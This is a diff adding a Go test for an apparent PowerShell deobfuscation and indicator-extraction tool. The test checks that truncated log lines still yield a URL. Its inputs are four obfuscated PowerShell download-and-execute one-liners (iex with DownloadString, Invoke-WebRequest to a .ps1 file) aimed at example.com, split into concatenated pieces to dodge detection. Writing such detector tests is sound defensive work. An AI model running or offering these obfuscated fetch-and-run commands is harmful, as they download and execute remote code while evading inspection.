@@ -824,3 +824,29 @@ func TestRunMakesNothingUp(t *testing.T) {
 		}
 	}
 }
+
+// TestRunCutOff: a line that a log cut off shows what is left of it, wherever
+// the cut is.
+func TestRunCutOff(t *testing.T) {
+	for _, src := range []string{
+		`iex ('IEX (New-Object Net.WebClient).Downlo'+'adString(''http://exam'+'ple.com/x'')'+'')`,
+		`iex(('IWR ht' + 'tp://exam' + 'ple.com/x' + ' -UseB' + 'asicParsing'))`,
+		`powershell -nop -c "iex ('iwr http://exam'+'ple.com/x'+' -OutFile y;'+'ls'+'dir')"`,
+		`if($q){iwr ('http://exam'+'ple.com/x') -OutFile ('a'+'b.ps1')}`,
+	} {
+		for end := strings.Index(src, "ple.com/x'") + len("ple.com/x'"); end <= len(src); end++ {
+			cut := src[:end]
+			if strings.Count(cut, "'")%2 != 0 {
+				continue // in a string
+			}
+			if r := Run(cut, Options{}); !hasIOC(r, "url", "http://example.com/x") {
+				t.Errorf("Run(%q)\n%s\n%+v", cut, layersOf(r), r.IOCs)
+			}
+		}
+	}
+	for _, src := range []string{`$x = 'a' +`, "foo $i++", "foo # c++ +"} {
+		if r := Run(src, Options{}); len(r.Layers) != 0 {
+			t.Errorf("Run(%q): %s", src, layersOf(r))
+		}
+	}
+}
